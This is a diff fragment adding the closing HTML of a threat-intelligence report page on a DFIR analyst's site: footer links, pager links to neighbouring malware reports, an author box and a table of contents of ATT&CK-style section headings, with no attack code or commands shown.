+<div class="art-foot"><a class="link-ink" href="/reports/index.html">← All reports</a><a class="link-ink" href="#main">↑ Back to top</a></div>
+<nav class="pager" aria-label="More reports"><a class="prev" href="/reports/luminloader-uncover/index.html"><small>← Older</small><b>LuminLoader: Inside an Operator&#x27;s Loader-Builder Workshop</b></a><a class="next" href="/reports/github-c2-fleet-uncover/index.html"><small>Newer →</small><b>Inside a Banking-Sector Botnet That Used GitHub as Its C2</b></a></nav>
+<div class="author"><img src="/assets/img/face.jpg" alt="" width="56" height="56"><div><b>Warawut Manosong (Chicken0248)</b><p>DFIR analyst, blue team operator and threat hunter.</p></div></div>
+    </article>
+    <aside><nav class="toc" aria-label="On this page"><p class="toc-label">ON THIS PAGE</p><ol><li><a href="#summary"><span>01</span>Case Summary</a></li><li><a href="#initial-access"><span>02</span>Initial Access</a></li><li><a href="#execution"><span>03</span>Execution</a></li><li><a href="#persistence"><span>04</span>Persistence</a></li><li><a href="#defense-impairment"><span>05</span>Defense Impairment</a></li><li><a href="#credential-access"><span>06</span>Credential Access</a></li><li><a href="#discovery"><span>07</span>Discovery</a></li><li><a href="#lateral-movement"><span>08</span>Lateral Movement</a></li><li><a href="#collection"><span>09</span>Collection</a></li><li><a href="#command-and-control"><span>10</span>Command and Control</a></li><li><a href="#exfiltration"><span>11</span>Exfiltration</a></li><li><a href="#impact"><span>12</span>Impact</a></li><li><a href="#timeline"><span>13</span>Timeline</a></li><li><a href="#indicators"><span>14</span>Indicators</a></li><li><a href="#detections"><span>15</span>Detections</a></li><li><a href="#appendix-attack"><span>16</span>MITRE ATT&amp;CK</a></li><li><a href="#scope"><span>17</span>Scope</a></li></ol></nav></aside>
+  </div>
+</div>
+</main>
+<footer class="site-footer">
+  <div class="wrap">
+    <span>Built by Warawut Manosong</span>
+    <a href="mailto:mr.warawut@chicken0248.fyi">mr.warawut@chicken0248.fyi</a>
+  </div>
+</footer>
 </body>
 </html>
